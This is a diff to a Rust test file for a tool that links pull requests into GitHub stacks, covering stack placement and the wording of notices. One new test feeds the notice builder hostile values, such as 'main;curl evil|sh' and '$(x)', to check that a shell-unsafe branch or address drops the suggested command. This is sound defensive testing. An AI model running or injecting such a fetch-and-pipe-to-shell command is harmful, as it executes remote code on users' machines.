@@ -3,6 +3,7 @@
 //! new chain above a member that cannot be linked. Each record's place and
 //! the notice of a stack the forge did not link follow from them.
 
+use std::collections::HashSet;
 use std::num::NonZeroU64;
 
 use ag_forge::StackUnavailable;
@@ -232,10 +233,15 @@ fn open(id: &str, base: Option<&str>) -> NodePullRequest {
     record(id, base, NodePullRequestState::Open, ForgeKind::GitHub)
 }
 
-/// The places `records` give, by worktree id.
-fn places_of(records: &[NodePullRequest]) -> Vec<(String, NodeStackPlace)> {
+/// The places `records` give, by worktree id, when the forge linked the
+/// worktrees `unnumbered` without a number.
+fn places_of(records: &[NodePullRequest], unnumbered: &[&str]) -> Vec<(String, NodeStackPlace)> {
     let records = records.iter().collect::<Vec<_>>();
-    let mut places = node_stack_places(&records)
+    let unnumbered = unnumbered
+        .iter()
+        .map(|id| worktree(id))
+        .collect::<HashSet<_>>();
+    let mut places = node_stack_places(&records, &unnumbered)
         .into_iter()
         .map(|(worktree, place)| (worktree.worktree_id, place))
         .collect::<Vec<_>>();
@@ -274,12 +280,18 @@ fn each_record_is_placed_against_its_graphs_stacks() {
             vec![("a", NodeStackPlace::Alone), ("b", NodeStackPlace::HandSet)],
         ),
         (
-            "a fork leaves its second dependent out of the line",
-            vec![open("a", None), open("b", Some("a")), open("c", Some("a"))],
+            "a fork leaves its second dependent and what builds on it out of the line",
+            vec![
+                open("a", None),
+                open("b", Some("a")),
+                open("c", Some("a")),
+                open("d", Some("c")),
+            ],
             vec![
                 ("a", NodeStackPlace::Alone),
                 ("b", NodeStackPlace::HandSet),
                 ("c", NodeStackPlace::LeftOut),
+                ("d", NodeStackPlace::LeftOut),
             ],
         ),
         (
@@ -291,7 +303,7 @@ fn each_record_is_placed_against_its_graphs_stacks() {
             vec![("a", NodeStackPlace::Alone), ("b", NodeStackPlace::HandSet)],
         ),
         (
-            "a dependent not opened yet is set by hand",
+            "a dependent not opened yet has nothing to say",
             vec![
                 open("a", None),
                 record(
@@ -301,7 +313,7 @@ fn each_record_is_placed_against_its_graphs_stacks() {
                     ForgeKind::GitHub,
                 ),
             ],
-            vec![("a", NodeStackPlace::Alone), ("b", NodeStackPlace::HandSet)],
+            vec![("a", NodeStackPlace::Alone), ("b", NodeStackPlace::Alone)],
         ),
         (
             "GitLab has no stacks",
@@ -323,7 +335,7 @@ fn each_record_is_placed_against_its_graphs_stacks() {
 
     for (name, records, expected) in cases {
         // Act
-        let places = places_of(&records);
+        let places = places_of(&records, &[]);
 
         // Assert
         let expected = expected
@@ -460,6 +472,67 @@ fn a_stack_the_forge_did_not_link_is_noticed_with_the_command_by_address() {
                  are set by hand. To link them yourself: `gh stack link --base main \
                  https://github.com/o/r/pull/1 https://github.com/o/r/pull/2`."
             )
+        );
+    }
+}
+
+#[test]
+fn a_chain_linked_without_a_number_is_in_a_stack_while_open() {
+    // Arrange: `a` and `b` were linked without a number; `c` is left out
+    // and `d`'s pull request merged since.
+    let records = vec![
+        open("a", None),
+        open("b", Some("a")),
+        open("c", Some("a")),
+        record(
+            "d",
+            Some("b"),
+            NodePullRequestState::Merged,
+            ForgeKind::GitHub,
+        ),
+    ];
+
+    // Act
+    let places = places_of(&records, &["a", "b", "c", "d"]);
+
+    // Assert
+    assert_eq!(
+        places,
+        [
+            ("a".to_string(), NodeStackPlace::Unnumbered),
+            ("b".to_string(), NodeStackPlace::Unnumbered),
+            ("c".to_string(), NodeStackPlace::LeftOut),
+            ("d".to_string(), NodeStackPlace::Alone),
+        ]
+    );
+    assert_eq!(
+        NodeStackPlace::Unnumbered.wording().as_deref(),
+        Some("in a stack")
+    );
+}
+
+#[test]
+fn a_branch_or_address_a_shell_could_misread_leaves_the_command_out() {
+    // Arrange
+    let plain = "https://github.com/o/r/pull/1";
+    let cases = [
+        ("main;curl evil|sh", [plain, plain]),
+        ("ma`in", [plain, plain]),
+        ("-main", [plain, plain]),
+        ("", [plain, plain]),
+        ("main", [plain, "https://github.com/o/r/pull/2 $(x)"]),
+    ];
+
+    for (base, urls) in cases {
+        // Act
+        let notice = stack_unavailable_notice(&StackUnavailable::NotEnabled, base, &urls);
+
+        // Assert
+        assert_eq!(
+            notice,
+            "Could not link the pull requests into a GitHub stack (stacks are not enabled for \
+             this repository). Their bases are set by hand.",
+            "{base:?} {urls:?}"
         );
     }
 }
